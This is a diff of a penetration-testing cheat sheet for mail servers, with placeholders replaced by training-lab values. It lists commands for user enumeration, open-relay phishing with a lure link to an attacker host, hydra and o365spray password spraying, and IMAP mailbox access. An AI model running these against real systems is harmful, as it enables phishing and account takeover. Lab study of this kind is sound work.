@@ -23,11 +23,11 @@ Identify valid email addresses for password spraying, abuse open relays to send 
 
 ```bash
 # MX Record Lookup (Find Mail Servers)
-host -t mx <DOMAIN>
-dig mx <DOMAIN> | grep "MX"
+host -t mx inlanefreight.local
+dig mx inlanefreight.local | grep "MX"
 
 # Nmap Service & Script Scan
-nmap -p 25,110,143,465,587,993,995 --script smtp-commands,smtp-enum-users,smtp-open-relay,smtp-ntlm-info <TARGET_IP> -oA mail_enum
+nmap -p 25,110,143,465,587,993,995 --script smtp-commands,smtp-enum-users,smtp-open-relay,smtp-ntlm-info 172.16.5.25 -oA mail_enum
 ```
 
 ## Manual
@@ -35,7 +35,7 @@ nmap -p 25,110,143,465,587,993,995 --script smtp-commands,smtp-enum-users,smtp-o
 ### Banner & Capabilities
 
 ```bash
-nc -nv <TARGET_IP> 25
+nc -nv 172.16.5.25 25
 EHLO test.com
 # Look for: VRFY, EXPN, AUTH LOGIN, STARTTLS
 ```
@@ -96,7 +96,7 @@ EHLO test.com
 
 ```bash
 # Manual VRFY
-nc -nv <TARGET_IP> 25
+nc -nv 172.16.5.25 25
 EHLO test.com
 VRFY root
 # 250 = Valid, 550 = Invalid
@@ -106,10 +106,10 @@ VRFY root
 
 ```bash
 # Automated RCPT TO Enum (Most Reliable)
-smtp-user-enum -M RCPT -U /usr/share/seclists/Usernames/metasploit/unix_users.txt -t <TARGET_IP> -D <DOMAIN>
+smtp-user-enum -M RCPT -U /usr/share/seclists/Usernames/metasploit/unix_users.txt -t 172.16.5.25 -D inlanefreight.local
 
 # Nmap Script
-nmap -p 25 --script smtp-enum-users --script-args smtp-enum-users.methods={VRFY,EXPN,RCPT} <TARGET_IP>
+nmap -p 25 --script smtp-enum-users --script-args smtp-enum-users.methods={VRFY,EXPN,RCPT} 172.16.5.25
 ```
 
 ### NEXT
@@ -126,16 +126,16 @@ Use valid usernames for **Password Spraying**.
 ### CHECK
 
 ```bash
-nmap -p 25 --script smtp-open-relay <TARGET_IP>
+nmap -p 25 --script smtp-open-relay 172.16.5.25
 ```
 
 ### EXPLOIT
 
 ```bash
 # Send Phishing Email via Swaks
-swaks --to victim@<DOMAIN> --from admin@<DOMAIN> --server <TARGET_IP> \
+swaks --to victim@inlanefreight.local --from admin@inlanefreight.local --server 172.16.5.25 \
 --header 'Subject: Urgent Password Reset' \
---body 'Click here: http://<ATTACKER_IP>/phish'
+--body 'Click here: http://172.16.5.200/phish'
 ```
 
 > [!WARNING]  
@@ -152,12 +152,12 @@ swaks --to victim@<DOMAIN> --from admin@<DOMAIN> --server <TARGET_IP> \
 
 ```bash
 # On-Prem (POP3/IMAP/SMTP)
-hydra -L users.txt -p 'Company123!' -f <TARGET_IP> pop3
-hydra -L users.txt -p 'Company123!' -f <TARGET_IP> imap
+hydra -L users.txt -p 'Company123!' -f 172.16.5.25 pop3
+hydra -L users.txt -p 'Company123!' -f 172.16.5.25 imap
 
 # Office 365 (Cloud)
-python3 o365spray.py --validate --domain <DOMAIN>
-python3 o365spray.py --spray -U users.txt -p 'Spring2024!' --domain <DOMAIN>
+python3 o365spray.py --validate --domain inlanefreight.local
+python3 o365spray.py --spray -U users.txt -p 'Spring2024!' --domain inlanefreight.local
 ```
 
 > [!WARNING]  
@@ -174,7 +174,7 @@ python3 o365spray.py --spray -U users.txt -p 'Spring2024!' --domain <DOMAIN>
 
 ```bash
 # Manual IMAP Access
-telnet <TARGET_IP> 143
+telnet 172.16.5.25 143
 1 login "user@domain.com" "password"
 2 select "INBOX"
 3 FETCH 1 BODY[]
@@ -193,10 +193,10 @@ After exploitation:
 
 ```bash
 # Verify valid user
-smtp-user-enum -M RCPT -u admin -t <TARGET_IP> -D <DOMAIN>
+smtp-user-enum -M RCPT -u admin -t 172.16.5.25 -D inlanefreight.local
 
 # Verify mailbox access
-curl -k imaps://<TARGET_IP>/INBOX -u user:pass
+curl -k imaps://172.16.5.25/INBOX -u user:pass
 ```
 
 > [!SUCCESS]  
@@ -233,13 +233,13 @@ SMTP ATTACKS
 
 |Goal|Command|
 |---|---|
-|MX Lookup|`dig mx <DOMAIN>`|
-|User Enum (RCPT)|`smtp-user-enum -M RCPT -U users.txt -t <IP> -D <DOM>`|
-|Open Relay|`nmap -p 25 --script smtp-open-relay <IP>`|
-|Send Email|`swaks --to u@d --from a@evil --server <IP>`|
-|Pop3 Spray|`hydra -L users.txt -p Pass123 -f <IP> pop3`|
+|MX Lookup|`dig mx inlanefreight.local`|
+|User Enum (RCPT)|`smtp-user-enum -M RCPT -U users.txt -t 172.16.5.25 -D <DOM>`|
+|Open Relay|`nmap -p 25 --script smtp-open-relay 172.16.5.25`|
+|Send Email|`swaks --to u@d --from a@evil --server 172.16.5.25`|
+|Pop3 Spray|`hydra -L users.txt -p Pass123 -f 172.16.5.25 pop3`|
 |O365 Spray|`o365spray.py --spray -U users.txt -p Pass123 --domain d`|
-|IMAP Login|`telnet <IP> 143` → `1 login "u" "p"`|
+|IMAP Login|`telnet 172.16.5.25 143` → `1 login "u" "p"`|
 |Fetch Email|`2 select "INBOX"` → `3 FETCH 1 BODY[]`|
 
 ---
